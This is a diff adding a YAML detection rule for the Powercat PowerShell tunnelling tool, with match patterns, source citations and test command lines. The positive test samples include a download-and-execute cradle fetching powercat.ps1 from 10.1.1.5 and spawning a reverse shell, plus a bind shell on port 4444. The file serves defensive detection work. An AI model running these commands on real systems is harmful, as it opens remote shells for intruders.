@@ -1,0 +1,46 @@
+id: powercat
+name: Powercat
+category: tunnel
+stage: tunneling
+platform: windows
+summary: PowerShell native Netcat implementation (powercat.ps1) supporting TCP/UDP/DNS reverse shells, port relays, and standalone payload generation; observed in active ransomware affiliate toolkits (e.g. Fog / DFIR Report 2025).
+severity: critical
+confidence: official
+action: alert_host
+dc_action: alert_host
+office_action: alert_host
+repo: https://github.com/besimorhino/powercat
+tags:
+- tunnel
+- reverse-shell
+- powershell
+- ransomware-ttp
+- windows
+first_seen: '2026-12-12'
+last_verified: '2026-12-12'
+indicators:
+  cmdlines:
+  - value: '*powercat.ps1*'
+    platform: windows
+    evidence_type: source_code
+    source: https://github.com/besimorhino/powercat/blob/master/powercat.ps1#L1
+    evidence_ref: powercat.ps1:L1
+    evidence_quote: function powercat
+  - value: '*powercat -c *'
+    platform: windows
+    evidence_type: source_code
+    source: https://github.com/besimorhino/powercat/blob/master/powercat.ps1#L99
+    evidence_ref: powercat.ps1:L99
+    evidence_quote: powercat -c 10.1.1.1 -p 443 -e cmd -v
+  - value: '*powercat -l *'
+    platform: windows
+    evidence_type: source_code
+    source: https://github.com/besimorhino/powercat/blob/master/powercat.ps1#L71
+    evidence_ref: powercat.ps1:L71
+    evidence_quote: powercat, like 'aaaaaa' | powercat -c 10.1.1.1 -p 80
+tests:
+  positive_cmdlines:
+  - powershell -ep bypass -c IEX (New-Object Net.WebClient).DownloadString('http://10.1.1.5/powercat.ps1'); powercat -c 10.1.1.5 -p 4444 -e cmd
+  - powershell -c powercat -l -p 4444 -e cmd
+  negative_cmdlines:
+  - powershell -c Get-Process
